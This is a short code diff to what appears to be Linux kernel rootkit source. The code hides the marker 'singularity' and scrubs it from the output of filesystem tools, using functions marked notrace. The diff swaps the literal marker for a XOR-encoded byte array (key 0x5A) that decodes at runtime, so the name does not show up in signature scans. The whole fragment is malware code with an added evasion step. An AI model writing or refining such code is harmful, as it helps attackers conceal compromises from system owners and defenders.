@@ -192,11 +192,20 @@ static notrace bool buffer_has_taint(const char *buf, size_t len)
     return memmem_ci(buf, len, "taint", 5) != NULL;
 }
 
+/* F2: XOR-decoded identity string (key=0x5A); decoded once on first use */
+static notrace const char *nch_str_singularity(void)
+{
+    static unsigned char buf[] = { 0x29,0x33,0x34,0x3d,0x2f,0x36,0x3b,0x28,0x33,0x2e,0x23,0x00 };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while(*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+
 static notrace bool buffer_has_marker(const char *buf, size_t len)
 {
     if (!buf || len == 0)
         return false;
-    return memmem_ci(buf, len, "singularity", 11) != NULL;
+    return memmem_ci(buf, len, nch_str_singularity(), 11) != NULL;
 }
 
 static notrace bool process_has_block_device_open(void)
@@ -338,7 +347,7 @@ static notrace void sanitize_fs_tool_buffer_inplace(char *buf, size_t len)
     remaining = len;
     
     while (remaining >= pattern_len) {
-        found = memmem_ci(ptr, remaining, "singularity", pattern_len);
+        found = memmem_ci(ptr, remaining, nch_str_singularity(), pattern_len);
         if (!found)
             break;
         
